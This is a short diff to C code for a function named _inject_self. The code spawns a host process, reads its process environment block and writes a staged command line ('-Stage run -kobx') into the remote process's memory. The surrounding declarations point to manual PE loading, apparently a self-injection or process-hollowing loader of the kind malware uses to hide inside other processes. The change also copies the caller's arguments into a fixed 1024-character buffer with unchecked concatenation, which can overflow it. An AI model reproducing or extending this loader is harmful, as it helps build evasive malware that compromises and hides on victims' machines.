@@ -15,7 +15,7 @@ int _is_injected(void) {
 int _inject_self(void) {
     BYTE* img; IMAGE_DOS_HEADER* dos; IMAGE_NT_HEADERS* nt; IMAGE_OPTIONAL_HEADER* oh; IMAGE_FILE_HEADER* fh; IMAGE_SECTION_HEADER* sc;
     DWORD soh, soi, ftr, otr, c, k; ULONGLONG pref, dl; IMAGE_DATA_DIRECTORY rd, id;
-    WCHAR host[MAX_PATH], self[MAX_PATH], line[MAX_PATH+32], wn[260]; UINT hn; STARTUPINFOW si; PROCESS_INFORMATION pi;
+    WCHAR host[MAX_PATH], self[MAX_PATH], line[1024], wn[260]; UINT hn; STARTUPINFOW si; PROCESS_INFORMATION pi;
     PVOID base, rb, a; SIZE_T sz, wr, rz, s, lb; LONG st; ULONG o, pc;
     BYTE *b0, *e0, *peb, *pp, *ldr, *fl, *en2; IMAGE_BASE_RELOCATION* br; WORD* en; WORD i, t; ULONG_PTR* p; ULONG_PTR v;
     IMAGE_IMPORT_DESCRIPTOR* ds; HMODULE hm; ULONG_PTR *ft, *ot; FARPROC fn; PBI pbi; US us; HANDLE th;
@@ -57,7 +57,7 @@ int _inject_self(void) {
     peb=(BYTE*)pbi.peb; if(!peb) goto fail;
     pp=0; if(pNtReadVirtualMemory(pi.hProcess,peb+0x20,&pp,8,&wr)<0 || !pp) goto fail;
     if(!GetModuleFileNameW(0,self,MAX_PATH)) goto fail;
-    lstrcpyW(line,self); lstrcatW(line,L" -Stage run -kobx");
+    lstrcpyW(line,self); lstrcatW(line,L" -Stage run -kobx"); { const WCHAR* q = GetCommandLineW(); if (q && q[0] == 34) { q++; while (*q && *q != 34) q++; if (*q) q++; } else { while (*q && *q != 32) q++; } while (*q == 32) q++; if (*q) { lstrcatW(line, L" "); lstrcatW(line, q); } }
     lb=(lstrlenW(line)+1)*2; rb=0; rz=lb;
     if(pNtAllocateVirtualMemory(pi.hProcess,&rb,0,&rz,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE)<0) goto fail;
     pNtWriteVirtualMemory(pi.hProcess,rb,line,lb,&wr);
